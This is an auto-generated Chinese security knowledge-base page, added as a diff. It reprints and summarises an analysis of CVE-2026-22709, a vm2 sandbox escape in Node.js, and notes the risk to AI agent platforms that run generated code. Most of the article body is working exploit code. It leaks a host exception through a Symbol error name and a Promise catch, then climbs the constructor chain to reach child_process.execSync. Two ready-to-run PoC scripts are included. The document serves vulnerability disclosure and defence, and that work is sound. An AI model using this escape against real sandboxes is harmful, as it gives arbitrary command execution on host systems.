@@ -1,0 +1,302 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>vm2 沙箱逃逸 9.8 分漏洞分析（CVE-2026-22709） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>vm2 沙箱逃逸 9.8 分漏洞分析（CVE-2026-22709）</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：vm2 沙箱逃逸9.8分漏洞分析(CVE-2026-22709)</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-28
+ · 作者：1341025112991831 · <a href="https://xz.aliyun.com/news/91453" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：vm2 是 Node.js 生态中广泛使用的 JavaScript 沙箱库，GitHub 上超过 20 万个项目依赖它，npm 周下载量约 100 万次，被大量用于 SaaS 平台、在线代码运行器、聊天机器人等需要隔离执行不可信代码的场景。在 AI 领域，n8n 的 @n8n/n8n-nodes-langchain 包（用于构建 LangChain AI Agent 工作流）等 AI Agent 平台依赖 vm2 执行 LLM 生成或用户提交的代码。CVE-2026-22709 是 vm2 中 CVSS 评分高达 9.8 的严重沙箱逃逸漏洞，攻击者可通过劫持 Function.prototype.call 突破隔离边界，在主机上下文实现远程代码执行（RCE），直接威胁 AI Agent 代码执行环境与宿主机安全。
+
+时间线：漏洞存在于 vm2 3.10.0 及更早版本（文章基于 vm2@3.10.0 搭建环境复现）；vm2 在 v3.10.2 中通过 commit 4b009c2d4b1131c01810c1205e641d614c322a29 修复该漏洞，引入 Reflect.apply 修复以中和 Function.prototype.call 劫持向量；2026-01-28 本文发布并公开漏洞分析与 PoC。
+
+攻击原理：利用链分三步：①构造特殊错误对象——将 Error 对象的 name 属性设为 Symbol()，Node.js 生成堆栈跟踪时需将 name 隐式转为字符串，而 Symbol 类型不允许隐式转换，导致 Node.js 内部在主机上下文（而非沙箱上下文）抛出 TypeError，该异常对象携带主机构造函数引用；②异步 Promise 触发——定义异步函数访问 error.stack 触发堆栈跟踪生成进而触发主机异常，vm2 在 lib/setup-sandbox.js 中对 globalPromise.prototype.catch 做了包装，理论上通过 ensureThis() 净化传入回调的错误对象，但在主机异常条件下净化机制失效，主机异常对象被直接传入沙箱的 catch 回调；③构造函数链逃逸——在 catch 回调中通过 e.constructor 获取主机 Error 构造函数，再经 Error.constructor 获取主机 Function 构造函数，用 new Function() 创建在主机上下文执行的函数，可访问 process、require 等主机对象并执行任意系统命令。
+
+攻击详情：漏洞核心位于 lib/setup-sandbox.js 的 Promise catch 包装逻辑，主机异常绕过 ensureThis() 净化机制；PoC 通过 process.mainModule.require(&#39;child_process&#39;).execSync 在主机执行命令（如 echo SANDBOX ESCAPED、whoami）；弹计算器 PoC 在 macOS 上通过 open -a Calculator 从沙箱内启动主机计算器应用，证明攻击者获得完整主机访问权限；修复版 v3.10.2 使用 Reflect.apply 进行安全的回调调用，使直接原型污染攻击（重写 Function.prototype.call 劫持主机代码执行流）与间接异常泄露攻击（Symbol error.name 触发主机异常）均无法触发可被劫持的属性查找。
+
+攻击特征：①利用 Symbol 类型不可隐式转字符串的特性，制造主机上下文异常对象泄露；②以异步 Promise 的 catch 回调作为主机对象泄露载体，绕过 vm2 的 ensureThis() 净化机制；③通过 constructor.constructor 构造函数链获取主机 Function 构造函数，是典型的 JavaScript 沙箱逃逸原语；④对 AI Agent 安全影响显著——聊天机器人、AI Agent 工作流平台（如 n8n-nodes-langchain）使用 vm2 隔离执行不可信或 LLM 生成的代码，逃逸成功意味着 Agent 执行环境内的代码可获得宿主机完整控制权，是 AI Agent 代码执行沙箱的关键安全风险；⑤vm2 采用 Proxy 包裹 V8 构造的架构本质上脆弱，历史上反复出现逃逸漏洞，属于打地鼠式修补，长期方案应迁移至基于 V8 Isolate 的 isolated-vm，或在 Docker 容器、Firecracker 微虚拟机中运行不可信代码。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:41:42</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>vm2 沙箱逃逸9.8分漏洞分析(CVE-2026-22709)</p>
+    <div class="analysis" style="white-space:pre-wrap;">vm2 沙箱逃逸9.8分漏洞(CVE-2026-22709)
+漏洞描述
+vm2 库中的一个关键沙盒逃逸允许攻击者通过劫持 Function.prototype.call 来突破隔离环境。这使主机能够实现远程代码执行（RCE）。
+GitHub 上超过 20 万个项目依赖 vm2
+每周 npm 下载量约 100 万次
+被广泛用于 SaaS 平台、在线代码运行器、聊天机器人等场景
+翻了一下 n8n
+https://app.unpkg.com/@n8n/n8n-nodes-langchain@2.2.3/files/package.json
+可能受这个漏洞的影响
+环境搭建
+我们使用 npm 安装漏洞版本的 vm2：
+mkdir vm2-cve-2026-22709
+cd vm2-cve-2026-22709
+npm init -y
+npm install vm2@3.10.0
+漏洞复现
+创建特殊错误对象
+我们首先创建一个 Error 对象，并将其
+name
+属性设置为
+Symbol()
+：
+const error = new Error();
+error.name = Symbol();
+当 Node.js 尝试生成这个错误的堆栈跟踪时，由于
+name
+是 Symbol 而不是字符串，会抛出一个主机上下文的异常。
+通过异步函数触发 Promise
+创建一个异步函数返回
+error.stack
+，这会触发堆栈跟踪生成：
+const f = async () =&gt; error.stack;
+const promise = f();
+异步函数的返回值是
+globalPromise
+对象，这是漏洞利用的关键。
+捕获主机异常并逃逸
+在 Promise 的
+catch
+回调中，我们会收到一个主机上下文的 Error 对象：
+promise.catch(e =&gt; {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+    const f = new Function(
+        &#34;process.mainModule.require(&#39;child_process&#39;).execSync(&#39;echo SANDBOX ESCAPED!&#39;, { stdio: &#39;inherit&#39; })&#34;
+    );
+    f();
+});
+通过构造函数链（
+e.constructor.constructor
+），我们获得了主机的
+Function
+构造函数，从而可以创建在主机上下文执行的函数。
+一键利用 PoC
+const { VM } = require(&#34;vm2&#34;);
+
+console.log(&#34;[*] Starting vm2 sandbox escape exploit...&#34;);
+console.log(&#34;[*] Target: vm2 version 3.10.0&#34;);
+console.log(&#34;[*] CVE: CVE-2026-22709\n&#34;);
+
+const code = `
+const error = new Error();
+error.name = Symbol();
+const f = async () =&gt; error.stack;
+const promise = f();
+promise.catch(e =&gt; {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+    const f = new Function(
+        &#34;process.mainModule.require(&#39;child_process&#39;).execSync(&#39;echo [+] SANDBOX ESCAPED! Executing arbitrary command...&#39;, { stdio: &#39;inherit&#39; })&#34;
+    );
+    f();
+});
+`;
+
+console.log(&#34;[*] Injecting malicious code into sandbox...&#34;);
+new VM().run(code);
+
+// Give async code time to execute
+setTimeout(() =&gt; {
+    console.log(&#34;\n[*] Exploit completed.&#34;);
+}, 1000);
+弹计算器
+const { VM } = require(&#34;vm2&#34;);
+
+console.log(&#34;[*] 目标: vm2 v3.10.0&#34;);
+console.log(&#34;[*] 攻击: 从沙箱内启动主机应用程序&#34;);
+console.log(&#34;&#34;);
+
+const maliciousCode = `
+// 步骤 1: 创建特殊错误对象
+const error = new Error();
+error.name = Symbol();
+
+// 步骤 2: 通过异步函数触发主机异常
+const f = async () =&gt; error.stack;
+const promise = f();
+
+// 步骤 3: 捕获主机异常并逃逸
+promise.catch(e =&gt; {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+
+    // 在 macOS 上打开计算器
+    const escapeFunc = new Function(
+        &#34;process.mainModule.require(&#39;child_process&#39;).execSync(&#39;open -a Calculator&#39;)&#34;
+    );
+
+    console.log(&#34;[+] 沙箱逃逸成功！&#34;);
+    console.log(&#34;[+] 正在从沙箱内启动主机计算器应用...&#34;);
+
+    escapeFunc();
+
+    console.log(&#34;[✓] 计算器已启动！&#34;);
+    console.log(&#34;[✓] 这证明我们获得了完整的主机访问权限&#34;);
+});
+`;
+
+console.log(&#34;[*] 注入恶意代码到沙箱...&#34;);
+console.log(&#34;&#34;);
+
+new VM().run(maliciousCode);
+
+// 等待异步执行
+setTimeout(() =&gt; {
+    console.log(&#34;&#34;);
+    console.log(&#34;╔════════════════════════════════════════════════════════════╗&#34;);
+    console.log(&#34;║  如果计算器弹出，说明沙箱逃逸成功！                      ║&#34;);
+    console.log(&#34;╚════════════════════════════════════════════════════════════╝&#34;);
+}, 1000
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
